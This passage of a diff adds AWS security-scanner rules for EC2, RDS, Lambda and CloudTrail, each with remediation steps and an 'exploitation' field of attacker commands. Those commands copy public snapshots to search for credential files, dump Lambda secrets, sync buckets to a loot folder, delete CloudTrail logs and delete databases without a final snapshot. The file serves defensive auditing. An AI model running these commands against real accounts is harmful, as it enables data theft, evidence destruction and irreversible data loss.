+    remediation: "Make snapshots private: aws ec2 modify-snapshot-attribute --snapshot-id SNAP --attribute createVolumePermission --operation-type remove --group-names all. Enable EBS snapshot blocking at the account level. Audit all public snapshots regularly."
+    exploitation: "aws ec2 describe-snapshots --owner-ids ACCOUNT_ID --filters Name=permissions.group,Values=all. Copy snapshot: aws ec2 copy-snapshot. Create volume: aws ec2 create-volume --snapshot-id SNAP. Attach and mount: search for /etc/shadow, ~/.ssh/, .env, database files, AWS credentials."
+    compliance:
+      - "CIS-AWS-2.2.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1530"
+      - "T1580"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/ebs-modifying-snapshot-permissions.html"
+
+  - id: CR-AWS-EC2-016
+    title: "EC2 instance using deprecated instance type"
+    severity: info
+    service: ec2
+    resource_type: instance
+    description: "An EC2 instance is running on a deprecated or previous-generation instance type (t1.micro, m1.*, m3.*, c1.*, etc.). Older instance types may lack security features available on current generation hardware."
+    impact: "Deprecated instance types may not support IMDSv2, EBS encryption, nitro hypervisor security features, or enhanced networking. They also have higher costs for equivalent performance and may be retired with limited notice."
+    remediation: "Migrate to current-generation instance types. Use AWS Compute Optimizer for right-sizing recommendations. Plan migration during maintenance windows to minimize disruption."
+    exploitation: "Older instance types may lack Nitro hypervisor protections. Pre-Nitro instances have different security properties. Some older types do not enforce IMDSv2, making SSRF-based credential theft easier."
+    compliance:
+      - "SOC2-CC6.1"
+      - "NIST-CM-2"
+    mitre_attack:
+      - "T1552.005"
+    references:
+      - "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/instance-types.html"
+
+  # ============================================================================
+  # RDS Rules (11)
+  # ============================================================================
+
+  - id: CR-AWS-RDS-001
+    title: "RDS instance publicly accessible"
+    severity: critical
+    service: rds
+    resource_type: instance
+    description: "An RDS database instance has the PubliclyAccessible flag set to true, allowing the database to be assigned a public IP address and potentially accessed from the internet."
+    impact: "Publicly accessible databases are exposed to brute-force attacks, SQL injection, and exploitation of database-specific vulnerabilities. Databases contain the most sensitive data in most organizations and should never be internet-facing."
+    remediation: "Modify the instance to disable public access: aws rds modify-db-instance --db-instance-identifier INSTANCE --no-publicly-accessible. Place RDS instances in private subnets. Use security groups to restrict access to application subnets only."
+    exploitation: "aws rds describe-db-instances --query 'DBInstances[?PubliclyAccessible==`true`].[DBInstanceIdentifier,Endpoint.Address,Engine]'. nmap -sV -p3306,5432,1433 ENDPOINT. mysql -h ENDPOINT -u admin -p. Try default credentials, known CVEs for the database engine version."
+    compliance:
+      - "CIS-AWS-2.3.1"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.2.1"
+      - "NIST-AC-4"
+    mitre_attack:
+      - "T1190"
+      - "T1110"
+    references:
+      - "https://docs.aws.amazon.com/AmazonRDS/latest/UserGuide/USER_VPC.WorkingWithRDSInstanceinaVPC.html"
+
+  - id: CR-AWS-RDS-002
+    title: "RDS instance not encrypted"
+    severity: high
+    service: rds
+    resource_type: instance
+    description: "An RDS database instance does not have encryption at rest enabled. RDS encryption uses KMS keys to encrypt the underlying storage, automated backups, read replicas, and snapshots."
+    impact: "Unencrypted RDS instances expose database contents if the underlying storage is compromised. Snapshots and backups are also unencrypted, and if shared or made public, all data is accessible in plaintext."
+    remediation: "Create an encrypted snapshot from the unencrypted instance, then restore a new encrypted instance from that snapshot. Enable encryption when creating new instances. Note: encryption cannot be enabled on existing instances directly."
+    exploitation: "aws rds describe-db-instances --query 'DBInstances[?StorageEncrypted==`false`].[DBInstanceIdentifier,Engine]'. Unencrypted snapshots can be shared: aws rds modify-db-snapshot-attribute to share to attacker account, then restore and access all data."
+    compliance:
+      - "CIS-AWS-2.3.2"
+      - "SOC2-CC6.7"
+      - "PCI-DSS-3.4"
+      - "NIST-SC-28"
+    mitre_attack:
+      - "T1530"
+    references:
+      - "https://docs.aws.amazon.com/AmazonRDS/latest/UserGuide/Overview.Encryption.html"
+
+  - id: CR-AWS-RDS-003
+    title: "RDS automated backup disabled"
+    severity: high
+    service: rds
+    resource_type: instance
+    description: "An RDS instance has automated backups disabled (BackupRetentionPeriod set to 0). Without automated backups, point-in-time recovery is not available, and data loss from deletion or corruption is permanent."
+    impact: "Disabled backups mean no point-in-time recovery capability. Accidental deletion, ransomware, SQL injection data manipulation, or malicious insider actions cannot be reversed. Data loss is permanent."
+    remediation: "Enable automated backups: aws rds modify-db-instance --db-instance-identifier INSTANCE --backup-retention-period 35. Set retention to 35 days (maximum). Configure backup windows during low-usage periods."
+    exploitation: "aws rds describe-db-instances --query 'DBInstances[?BackupRetentionPeriod==`0`].DBInstanceIdentifier'. Without backups, data destruction is irreversible. DROP TABLE or DELETE commands cannot be recovered. Ransomware targeting databases is especially effective."
+    compliance:
+      - "CIS-AWS-2.3.2"
+      - "SOC2-CC7.5"
+      - "PCI-DSS-10.7"
+    mitre_attack:
+      - "T1485"
+      - "T1486"
+    references:
+      - "https://docs.aws.amazon.com/AmazonRDS/latest/UserGuide/USER_WorkingWithAutomatedBackups.html"
+
+  - id: CR-AWS-RDS-004
+    title: "RDS instance not multi-AZ"
+    severity: medium
+    service: rds
+    resource_type: instance
+    description: "An RDS database instance is not configured for Multi-AZ deployment. Multi-AZ provides automatic failover to a standby instance in a different Availability Zone during infrastructure failures."
+    impact: "Single-AZ deployments have no automatic failover. AZ outages result in database downtime until the AZ recovers or manual intervention occurs. This increases the blast radius of AZ-level incidents."
+    remediation: "Enable Multi-AZ: aws rds modify-db-instance --db-instance-identifier INSTANCE --multi-az. This creates a synchronous standby in another AZ with automatic failover."
+    exploitation: "Single-AZ databases are more susceptible to denial-of-service. If an attacker can disrupt the specific AZ (network flooding, resource exhaustion), the database becomes unavailable with no automatic recovery."
+    compliance:
+      - "SOC2-CC7.5"
+      - "PCI-DSS-10.7"
+      - "NIST-CP-10"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://docs.aws.amazon.com/AmazonRDS/latest/UserGuide/Concepts.MultiAZ.html"
+
+  - id: CR-AWS-RDS-005
+    title: "RDS snapshot is public"
+    severity: critical
+    service: rds
+    resource_type: snapshot
+    description: "An RDS database snapshot is shared publicly, making it available to all AWS accounts. Public snapshots expose the complete database contents at the time of the snapshot."
+    impact: "Public RDS snapshots expose all database data including user records, credentials, financial data, and PII. Any AWS account can copy and restore the snapshot, gaining full access to the database contents."
+    remediation: "Remove public access: aws rds modify-db-snapshot-attribute --db-snapshot-identifier SNAPSHOT --attribute-name restore --values-to-remove all. Enable the rds-snapshots-public-prohibited AWS Config rule. Audit snapshot sharing regularly."
+    exploitation: "aws rds describe-db-snapshots --snapshot-type public --include-public. aws rds copy-db-snapshot --source-db-snapshot-identifier ARN --target-db-snapshot-identifier stolen-snap. aws rds restore-db-instance-from-db-snapshot to create instance. Connect and dump all data."
+    compliance:
+      - "CIS-AWS-2.3.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1530"
+      - "T1580"
+    references:
+      - "https://docs.aws.amazon.com/AmazonRDS/latest/UserGuide/USER_ShareSnapshot.html"
+
+  - id: CR-AWS-RDS-006
+    title: "RDS instance using default port"
+    severity: low
+    service: rds
+    resource_type: instance
+    description: "An RDS instance is using the default port for its database engine (3306 for MySQL, 5432 for PostgreSQL, 1433 for SQL Server, 1521 for Oracle). Default ports are the first targets for automated scanners."
+    impact: "Default ports are targeted by mass-scanning botnets and vulnerability scanners. While port changing is security through obscurity, it reduces noise from automated attacks and adds a minor hurdle for attackers."
+    remediation: "Create a new RDS instance with a non-default port or modify the port: aws rds modify-db-instance --db-instance-identifier INSTANCE --db-port-number NEW_PORT. Update application connection strings and security group rules."
+    exploitation: "nmap -sV -p3306,5432,1433,1521 TARGET. Default ports are the first scanned. Using non-default ports requires additional reconnaissance. Mass scanning tools default to standard ports."
+    compliance:
+      - "SOC2-CC6.6"
+      - "NIST-CM-2"
+    mitre_attack:
+      - "T1046"
+    references:
+      - "https://docs.aws.amazon.com/AmazonRDS/latest/UserGuide/Overview.DBInstance.Modifying.html"
+
+  - id: CR-AWS-RDS-007
+    title: "RDS deletion protection disabled"
+    severity: medium
+    service: rds
+    resource_type: instance
+    description: "An RDS instance does not have deletion protection enabled. Without deletion protection, the instance can be deleted by any IAM principal with the rds:DeleteDBInstance permission."
+    impact: "Accidental or malicious deletion of a production database causes immediate and potentially catastrophic data loss. Without deletion protection, a single API call can destroy the database."
+    remediation: "Enable deletion protection: aws rds modify-db-instance --db-instance-identifier INSTANCE --deletion-protection. Enable for all production instances. Combine with automated backups for defense in depth."
+    exploitation: "aws rds describe-db-instances --query 'DBInstances[?DeletionProtection==`false`].DBInstanceIdentifier'. With rds:DeleteDBInstance permission: aws rds delete-db-instance --db-instance-identifier INSTANCE --skip-final-snapshot. Immediate data destruction."
+    compliance:
+      - "SOC2-CC7.5"
+      - "PCI-DSS-10.7"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://docs.aws.amazon.com/AmazonRDS/latest/UserGuide/USER_DeleteInstance.html"
+
+  - id: CR-AWS-RDS-008
+    title: "RDS auto minor version upgrade disabled"
+    severity: low
+    service: rds
+    resource_type: instance
+    description: "An RDS instance has automatic minor version upgrades disabled. Minor version upgrades often include security patches and bug fixes that address known vulnerabilities."
+    impact: "Instances without auto minor version upgrade may run database engines with known security vulnerabilities. Delayed patching increases the window of exposure to exploits targeting database engine vulnerabilities."
+    remediation: "Enable auto minor version upgrades: aws rds modify-db-instance --db-instance-identifier INSTANCE --auto-minor-version-upgrade. Schedule maintenance windows during low-traffic periods."
+    exploitation: "aws rds describe-db-instances --query 'DBInstances[?AutoMinorVersionUpgrade==`false`].[DBInstanceIdentifier,EngineVersion]'. Check for known CVEs against the specific engine version. Exploit database-specific vulnerabilities (MySQL, PostgreSQL RCE CVEs)."
+    compliance:
+      - "SOC2-CC7.1"
+      - "PCI-DSS-6.2"
+      - "NIST-SI-2"
+    mitre_attack:
+      - "T1190"
+    references:
+      - "https://docs.aws.amazon.com/AmazonRDS/latest/UserGuide/USER_UpgradeDBInstance.Upgrading.html"
+
+  - id: CR-AWS-RDS-009
+    title: "RDS instance not using IAM authentication"
+    severity: medium
+    service: rds
+    resource_type: instance
+    description: "An RDS instance does not have IAM database authentication enabled. IAM authentication uses temporary tokens instead of database passwords, integrating with IAM roles and policies for access control."
+    impact: "Without IAM authentication, database passwords are static and must be managed separately. Passwords may be stored in configuration files, hardcoded in applications, or shared among team members, increasing compromise risk."
+    remediation: "Enable IAM authentication: aws rds modify-db-instance --db-instance-identifier INSTANCE --enable-iam-database-authentication. Create IAM policies granting rds-db:connect and generate authentication tokens in applications."
+    exploitation: "Without IAM auth, search for database passwords: grep -r 'password\\|passwd\\|DB_PASS' /etc/ /opt/ ~/.env. Check SSM parameters, Secrets Manager, and application configs. Static passwords are reusable and do not expire automatically."
+    compliance:
+      - "CIS-AWS-2.3.3"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2"
+    mitre_attack:
+      - "T1078"
+      - "T1552"
+    references:
+      - "https://docs.aws.amazon.com/AmazonRDS/latest/UserGuide/UsingWithRDS.IAMDBAuth.html"
+
+  - id: CR-AWS-RDS-010
+    title: "RDS Performance Insights disabled"
+    severity: info
+    service: rds
+    resource_type: instance
+    description: "RDS Performance Insights is not enabled on the instance. Performance Insights provides database performance monitoring including wait event analysis and top SQL queries."
+    impact: "Without Performance Insights, detecting anomalous database query patterns (data exfiltration queries, SQL injection attempts, unusual access patterns) is significantly harder. Performance anomalies from attacks may go unnoticed."
+    remediation: "Enable Performance Insights: aws rds modify-db-instance --db-instance-identifier INSTANCE --enable-performance-insights --performance-insights-retention-period 731. Free tier includes 7 days retention."
+    exploitation: "Without performance monitoring, SQL injection attacks and large data exports go undetected. An attacker running SELECT * FROM sensitive_table generates no performance alerts. Bulk data exfiltration via SQL queries is invisible."
+    compliance:
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1530"
+    references:
+      - "https://docs.aws.amazon.com/AmazonRDS/latest/UserGuide/USER_PerfInsights.html"
+
+  - id: CR-AWS-RDS-011
+    title: "RDS enhanced monitoring disabled"
+    severity: low
+    service: rds
+    resource_type: instance
+    description: "Enhanced Monitoring is not enabled for the RDS instance. Enhanced Monitoring provides real-time OS-level metrics including CPU, memory, file system, and disk I/O at 1-second granularity."
+    impact: "Without enhanced monitoring, security teams lack visibility into OS-level resource usage patterns that could indicate compromise, cryptomining, or resource abuse. Standard CloudWatch metrics only provide 1-minute granularity."
+    remediation: "Enable enhanced monitoring: aws rds modify-db-instance --db-instance-identifier INSTANCE --monitoring-interval 60 --monitoring-role-arn ROLE_ARN. Create the required monitoring IAM role."
+    exploitation: "Without OS-level monitoring, in-database attacks are harder to detect. Processes spawned via database exploits (xp_cmdshell, COPY FROM PROGRAM) may go unnoticed at the OS level."
+    compliance:
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1059"
+    references:
+      - "https://docs.aws.amazon.com/AmazonRDS/latest/UserGuide/USER_Monitoring.OS.html"
+
+  # ============================================================================
+  # Lambda Rules (8)
+  # ============================================================================
+
+  - id: CR-AWS-LAMBDA-001
+    title: "Lambda environment variable contains secrets"
+    severity: critical
+    service: lambda
+    resource_type: function
+    description: "A Lambda function has environment variables that contain sensitive values such as passwords, API keys, database credentials, or tokens. Environment variables are visible to anyone with lambda:GetFunctionConfiguration permissions."
+    impact: "Lambda environment variables are stored in plaintext in the function configuration. Any IAM principal with GetFunctionConfiguration access can read them. They appear in CloudTrail logs, deployment pipelines, and infrastructure-as-code repositories."
+    remediation: "Remove secrets from environment variables. Use AWS Secrets Manager or SSM Parameter Store SecureString to store secrets. Retrieve secrets at runtime using the Lambda execution role. Use Lambda extensions for caching secrets."
+    exploitation: "aws lambda list-functions. aws lambda get-function-configuration --function-name FUNC | jq '.Environment.Variables'. Search for DB_PASSWORD, API_KEY, SECRET, TOKEN, PRIVATE_KEY. Use discovered credentials for lateral movement to databases, APIs, and other services."
+    compliance:
+      - "SOC2-CC6.1"
+      - "PCI-DSS-6.5.3"
+      - "NIST-IA-5(7)"
+    mitre_attack:
+      - "T1552"
+      - "T1078"
+    references:
+      - "https://docs.aws.amazon.com/lambda/latest/dg/configuration-envvars.html"
+      - "https://docs.aws.amazon.com/secretsmanager/latest/userguide/retrieving-secrets_lambda.html"
+
+  - id: CR-AWS-LAMBDA-002
+    title: "Lambda function URL with no authentication"
+    severity: high
+    service: lambda
+    resource_type: function_url
+    description: "A Lambda function URL is configured with AuthType NONE, allowing anyone on the internet to invoke the function without any authentication or authorization."
+    impact: "Unauthenticated function URLs expose the Lambda function to the entire internet. Attackers can invoke the function, potentially accessing backend resources, exfiltrating data, or abusing the function for resource consumption and cost attacks."
+    remediation: "Change AuthType to AWS_IAM: aws lambda update-function-url-config --function-name FUNC --auth-type AWS_IAM. Use API Gateway with authentication for public endpoints. If NONE is required, implement authentication within the function code."
+    exploitation: "aws lambda list-function-url-configs --function-name FUNC. curl https://FUNCTION-URL.lambda-url.REGION.on.aws/ (invoke directly). Fuzz parameters: wfuzz -c -z file,params.txt https://FUNC-URL?FUZZ=test. Test for injection, SSRF, and data exposure through the function."
+    compliance:
+      - "SOC2-CC6.6"
+      - "PCI-DSS-6.5.10"
+      - "NIST-AC-3"
+    mitre_attack:
+      - "T1190"
+    references:
+      - "https://docs.aws.amazon.com/lambda/latest/dg/lambda-urls.html"
+
+  - id: CR-AWS-LAMBDA-003
+    title: "Lambda function with overprivileged IAM role"
+    severity: high
+    service: lambda
+    resource_type: function
+    description: "A Lambda function's execution role has overly broad permissions such as Action: * or administrative AWS managed policies. Lambda functions should follow least privilege with only the specific permissions required."
+    impact: "If the Lambda function has a code vulnerability (injection, SSRF, deserialization), the attacker inherits the function's excessive permissions. An overprivileged Lambda can be used to access any AWS resource the role permits."
+    remediation: "Create a custom IAM policy with only the specific actions and resources the function needs. Use AWS Access Analyzer to generate a least-privilege policy from CloudTrail logs. Remove managed policies like AdministratorAccess."
+    exploitation: "aws lambda get-function-configuration --function-name FUNC (get role ARN). aws iam list-attached-role-policies --role-name ROLE. If overprivileged and function has SSRF/injection: use the role to access S3, DynamoDB, Secrets Manager. Pacu: lambda__enum for Lambda privilege scanning."
+    compliance:
+      - "SOC2-CC6.3"
+      - "PCI-DSS-7.1"
+      - "NIST-AC-6"
+    mitre_attack:
+      - "T1078.004"
+      - "T1098"
+    references:
+      - "https://docs.aws.amazon.com/lambda/latest/dg/lambda-permissions.html"
+      - "https://docs.aws.amazon.com/lambda/latest/dg/access-control-identity-based.html"
+
+  - id: CR-AWS-LAMBDA-004
+    title: "Lambda function not in VPC"
+    severity: medium
+    service: lambda
+    resource_type: function
+    description: "A Lambda function is not configured to run within a VPC. Functions outside a VPC cannot access VPC-internal resources and are not subject to VPC-level network controls such as security groups and NACLs."
+    impact: "Non-VPC Lambda functions access the internet directly without passing through VPC security controls. If the function processes sensitive data or accesses databases, the lack of network-level controls increases risk."
+    remediation: "Configure the function to run in a VPC: aws lambda update-function-configuration --function-name FUNC --vpc-config SubnetIds=subnet-xxx,SecurityGroupIds=sg-xxx. Ensure NAT gateway is configured for internet access if needed."
+    exploitation: "Non-VPC Lambda functions have direct internet egress. If compromised, data exfiltration is unrestricted by VPC security groups or NACLs. The function also cannot access VPC-internal resources like private RDS instances."
+    compliance:
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.3"
+      - "NIST-AC-4"
+    mitre_attack:
+      - "T1190"
+    references:
+      - "https://docs.aws.amazon.com/lambda/latest/dg/configuration-vpc.html"
+
+  - id: CR-AWS-LAMBDA-005
+    title: "Lambda function using deprecated runtime"
+    severity: medium
+    service: lambda
+    resource_type: function
+    description: "A Lambda function uses a deprecated or end-of-life runtime (python2.7, nodejs8.10, nodejs10.x, dotnetcore2.1, ruby2.5, etc.). Deprecated runtimes no longer receive security patches."
+    impact: "Deprecated runtimes have known, unpatched security vulnerabilities. Functions running on these runtimes are vulnerable to language-level exploits. AWS may also disable creation of new functions using these runtimes."
+    remediation: "Update the function runtime to a supported version: aws lambda update-function-configuration --function-name FUNC --runtime python3.12. Test thoroughly before deploying to production. Use container images for maximum runtime control."
+    exploitation: "aws lambda list-functions --query 'Functions[?Runtime==`python2.7` || Runtime==`nodejs10.x`]'. Research CVEs for the specific runtime version. Python 2.7 has numerous known vulnerabilities. Deserialization attacks are easier on older runtimes."
+    compliance:
+      - "SOC2-CC7.1"
+      - "PCI-DSS-6.2"
+      - "NIST-SI-2"
+    mitre_attack:
+      - "T1190"
+    references:
+      - "https://docs.aws.amazon.com/lambda/latest/dg/lambda-runtimes.html"
+
+  - id: CR-AWS-LAMBDA-006
+    title: "Lambda function with publicly shared layer"
+    severity: medium
+    service: lambda
+    resource_type: layer
+    description: "A Lambda layer is shared publicly, making its code and dependencies available to all AWS accounts. Public layers may contain proprietary code, internal libraries, or configuration data."
+    impact: "Public Lambda layers expose internal code, dependencies, and potentially sensitive configuration. Attackers can download and analyze the layer for vulnerabilities, hardcoded credentials, and internal infrastructure details."
+    remediation: "Remove public sharing: aws lambda remove-layer-version-permission --layer-name LAYER --version-number VER --statement-id public. Share layers only with specific accounts that need access."
+    exploitation: "aws lambda list-layer-versions --layer-name LAYER. aws lambda get-layer-version --layer-name LAYER --version-number VER (get download URL). Download and analyze: search for credentials, internal endpoints, vulnerable dependencies. Reverse engineer proprietary code."
+    compliance:
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1552"
+      - "T1580"
+    references:
+      - "https://docs.aws.amazon.com/lambda/latest/dg/configuration-layers.html"
+
+  - id: CR-AWS-LAMBDA-007
+    title: "Lambda function without dead letter queue"
+    severity: low
+    service: lambda
+    resource_type: function
+    description: "A Lambda function does not have a dead letter queue (DLQ) configured. Failed invocations are silently discarded without any record of the failure, potentially losing important events."
+    impact: "Without a DLQ, failed Lambda invocations are lost silently. This can mask attacks (failed injection attempts), hide data processing errors, and make incident investigation difficult. Security-relevant events may be permanently lost."
+    remediation: "Configure a DLQ: aws lambda update-function-configuration --function-name FUNC --dead-letter-config TargetArn=arn:aws:sqs:REGION:ACCT:dlq-queue. Use SQS or SNS as the DLQ target. Monitor the DLQ for unusual failure patterns."
+    exploitation: "Without DLQ, attackers can probe Lambda functions with malformed inputs without leaving failure traces. Failed injection attempts, fuzzing results, and error responses are silently discarded. Reduces attacker's detection risk."
+    compliance:
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1562.001"
+    references:
+      - "https://docs.aws.amazon.com/lambda/latest/dg/invocation-async.html#invocation-dlq"
+
+  - id: CR-AWS-LAMBDA-008
+    title: "Lambda function with excessive timeout"
+    severity: low
+    service: lambda
+    resource_type: function
+    description: "A Lambda function has an excessively long timeout (close to the 15-minute maximum). Long timeouts increase the cost impact of denial-of-service attacks and resource abuse."
+    impact: "Functions with long timeouts can be abused for cryptomining, as a C2 proxy, or for sustained attacks against other services. Each long-running invocation incurs costs based on duration, amplifying financial impact of abuse."
+    remediation: "Set the timeout to the minimum required plus a reasonable buffer: aws lambda update-function-configuration --function-name FUNC --timeout SECONDS. Monitor actual execution duration and set timeout to 2-3x the p99 latency."
+    exploitation: "Long timeouts enable: cryptomining within Lambda (15 min per invocation). Using Lambda as a proxy for attacks. Sustained SSRF exploitation. Financial denial-of-service by triggering many concurrent long-running invocations."
+    compliance:
+      - "SOC2-CC6.1"
+      - "NIST-CM-2"
+    mitre_attack:
+      - "T1496"
+    references:
+      - "https://docs.aws.amazon.com/lambda/latest/dg/configuration-function-common.html"
+
+  # ============================================================================
+  # CloudTrail Rules (8)
+  # ============================================================================
+
+  - id: CR-AWS-CT-001
+    title: "CloudTrail not enabled"
+    severity: critical
+    service: cloudtrail
+    resource_type: trail
+    description: "AWS CloudTrail is not enabled in the account or region. CloudTrail records all API calls made in the account, providing the foundational audit log for security monitoring and incident response."
+    impact: "Without CloudTrail, there is no record of API activity. Attackers can create users, modify permissions, access data, and deploy resources without any audit trail. Incident response and forensics are impossible without these logs."
+    remediation: "Create a trail: aws cloudtrail create-trail --name org-trail --s3-bucket-name BUCKET --is-multi-region-trail --enable-log-file-validation. Start logging: aws cloudtrail start-logging --name org-trail. Use an organization trail for multi-account environments."
+    exploitation: "Without CloudTrail: all AWS API activity is invisible. Create backdoor users, exfiltrate data, modify infrastructure with no audit trail. aws iam create-user, aws s3 sync, aws ec2 run-instances - all completely unlogged."
+    compliance:
+      - "CIS-AWS-3.1"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+      - "NIST-AU-2"
+    mitre_attack:
+      - "T1562.008"
+    references:
+      - "https://docs.aws.amazon.com/awscloudtrail/latest/userguide/cloudtrail-create-a-trail-using-the-console-first-time.html"
+
+  - id: CR-AWS-CT-002
+    title: "CloudTrail not configured for multi-region"
+    severity: high
+    service: cloudtrail
+    resource_type: trail
+    description: "CloudTrail is not configured to log events across all AWS regions. Single-region trails only capture API calls made in that specific region, leaving activity in other regions invisible."
+    impact: "Attackers can operate in regions where CloudTrail is not active. Resources created in unmonitored regions (EC2 instances for cryptomining, S3 buckets for exfiltration) leave no audit trail."
+    remediation: "Enable multi-region logging: aws cloudtrail update-trail --name TRAIL --is-multi-region-trail. Verify: aws cloudtrail describe-trails --query 'trailList[*].[Name,IsMultiRegionTrail]'."
+    exploitation: "Determine which regions lack CloudTrail: aws cloudtrail describe-trails. Operate in unmonitored regions: aws ec2 run-instances --region us-west-1 (if only us-east-1 is monitored). Deploy cryptominers, exfiltration infrastructure, and C2 in dark regions."
+    compliance:
+      - "CIS-AWS-3.1"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1562.008"
+    references:
+      - "https://docs.aws.amazon.com/awscloudtrail/latest/userguide/receive-cloudtrail-log-files-from-multiple-regions.html"
+
+  - id: CR-AWS-CT-003
+    title: "CloudTrail log file validation disabled"
+    severity: medium
+    service: cloudtrail
+    resource_type: trail
+    description: "CloudTrail log file integrity validation is not enabled. Without validation, log files can be modified or deleted by an attacker without detection, undermining the integrity of the audit trail."
+    impact: "An attacker who gains access to the S3 bucket storing CloudTrail logs can modify or delete log entries to cover their tracks. Without integrity validation, there is no way to verify that logs have not been tampered with."
+    remediation: "Enable log file validation: aws cloudtrail update-trail --name TRAIL --enable-log-file-validation. Validate logs: aws cloudtrail validate-logs --trail-arn TRAIL_ARN --start-time START."
+    exploitation: "If log validation is disabled and S3 bucket is accessible: aws s3 rm s3://cloudtrail-bucket/AWSLogs/ --recursive (delete all logs). Modify specific log entries to remove evidence of attacker activity. Without validation, tampering is undetectable."
+    compliance:
+      - "CIS-AWS-3.2"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.5"
+      - "NIST-AU-9"
+    mitre_attack:
+      - "T1562.008"
+    references:
+      - "https://docs.aws.amazon.com/awscloudtrail/latest/userguide/cloudtrail-log-file-validation-intro.html"
+
+  - id: CR-AWS-CT-004
+    title: "CloudTrail logs not encrypted"
+    severity: medium
+    service: cloudtrail
+    resource_type: trail
+    description: "CloudTrail logs are not encrypted with a KMS customer-managed key (CMK). While S3 provides SSE-S3 encryption, CMK encryption provides additional access control and audit capabilities."
+    impact: "Without KMS encryption, CloudTrail logs are protected only by S3 access controls. KMS adds an additional authorization layer (kms:Decrypt required) and provides CloudTrail logging of who accessed the encryption key."
+    remediation: "Enable KMS encryption: aws cloudtrail update-trail --name TRAIL --kms-key-id KMS_KEY_ARN. Create a dedicated KMS key with restrictive key policy for CloudTrail log encryption."
+    exploitation: "Without KMS encryption, any principal with S3 access can read CloudTrail logs. Logs may reveal sensitive information: API calls with parameters, IP addresses, user agents, error messages. KMS adds the requirement for kms:Decrypt."
+    compliance:
+      - "CIS-AWS-3.5"
+      - "SOC2-CC6.7"
+      - "PCI-DSS-3.4"
+      - "NIST-AU-9"
+    mitre_attack:
+      - "T1530"
+    references:
+      - "https://docs.aws.amazon.com/awscloudtrail/latest/userguide/encrypting-cloudtrail-log-files-with-aws-kms.html"
+
+  - id: CR-AWS-CT-005
+    title: "CloudTrail not logging management events"
+    severity: high
+    service: cloudtrail
+    resource_type: trail
+    description: "CloudTrail is not configured to log management events (also called control plane operations). Management events include API calls that create, modify, or delete AWS resources."
+    impact: "Without management event logging, resource creation (EC2, IAM users, S3 buckets), permission changes, and security configuration modifications are not recorded. The most critical security events go unmonitored."
+    remediation: "Enable management events: aws cloudtrail put-event-selectors --trail-name TRAIL --event-selectors '[{\"ReadWriteType\":\"All\",\"IncludeManagementEvents\":true}]'. Log both read and write management events."
+    exploitation: "Without management event logging: aws iam create-user (invisible), aws ec2 authorize-security-group-ingress (invisible), aws s3api put-bucket-policy (invisible). All infrastructure changes are unlogged."
+    compliance:
+      - "CIS-AWS-3.1"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1562.008"
+    references:
+      - "https://docs.aws.amazon.com/awscloudtrail/latest/userguide/logging-management-events-with-cloudtrail.html"
+
+  - id: CR-AWS-CT-006
+    title: "CloudTrail not logging data events"
+    severity: medium
+    service: cloudtrail
+    resource_type: trail
+    description: "CloudTrail data events (S3 object-level operations, Lambda invocations) are not being logged. Data events capture the actual data access patterns that are critical for detecting data exfiltration."
+    impact: "Without S3 data events, individual object GetObject and PutObject calls are not recorded. An attacker can read or exfiltrate every object in every bucket without any log entry. Lambda invocation details are also invisible."
+    remediation: "Enable S3 data events: aws cloudtrail put-event-selectors --trail-name TRAIL --event-selectors '[{\"ReadWriteType\":\"All\",\"IncludeManagementEvents\":true,\"DataResources\":[{\"Type\":\"AWS::S3::Object\",\"Values\":[\"arn:aws:s3\"]}]}]'. Enable for Lambda as well."
+    exploitation: "Without data events: aws s3 sync s3://sensitive-bucket /tmp/loot (no per-object log). aws s3 cp s3://bucket/credentials.db /tmp/ (invisible). Mass data exfiltration leaves no trace at the object level. Only bucket-level management events are logged."
+    compliance:
+      - "CIS-AWS-3.6"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1530"
+      - "T1562.008"
+    references:
+      - "https://docs.aws.amazon.com/awscloudtrail/latest/userguide/logging-data-events-with-cloudtrail.html"
+
+  - id: CR-AWS-CT-007
+    title: "CloudTrail S3 bucket publicly accessible"
+    severity: critical
+    service: cloudtrail
+    resource_type: bucket
+    description: "The S3 bucket storing CloudTrail logs is publicly accessible. This exposes the complete audit trail of all AWS API activity to the internet."
+    impact: "Public CloudTrail logs expose every API call made in the account including: who did what, from which IP, using which credentials, and what parameters were passed. This is a goldmine for attackers performing reconnaissance."
+    remediation: "Immediately enable S3 Block Public Access on the CloudTrail bucket. Review and restrict the bucket policy. Enable access logging on the CloudTrail bucket. Consider using AWS CloudTrail Lake for managed log storage."
+    exploitation: "aws s3 ls s3://cloudtrail-bucket --no-sign-request. Download all logs: aws s3 sync s3://cloudtrail-bucket /tmp/logs --no-sign-request. Analyze for: IAM user names, role ARNs, IP addresses, API patterns, infrastructure layout, security tool configurations."
+    compliance:
+      - "CIS-AWS-3.3"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-10.5"
+      - "NIST-AU-9"
+    mitre_attack:
+      - "T1530"
+      - "T1580"
+    references:
+      - "https://docs.aws.amazon.com/awscloudtrail/latest/userguide/create-s3-bucket-policy-for-cloudtrail.html"
+
+  - id: CR-AWS-CT-008
+    title: "CloudTrail logs not sent to CloudWatch Logs"
+    severity: medium
+    service: cloudtrail
+    resource_type: trail
